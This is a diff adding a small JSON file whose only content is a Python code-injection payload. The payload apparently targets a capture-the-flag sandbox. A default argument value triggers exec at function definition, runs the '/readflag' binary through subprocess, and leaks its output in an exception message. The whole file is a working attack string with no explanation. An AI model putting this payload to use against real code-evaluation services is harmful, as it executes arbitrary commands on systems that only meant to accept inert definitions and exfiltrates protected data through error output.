@@ -1,0 +1,3 @@
+{
+  "code": "def _exfil(_x=exec(\"raise Exception(__import__('subprocess').check_output(['/readflag']).decode().strip())\")):\n    pass"
+}
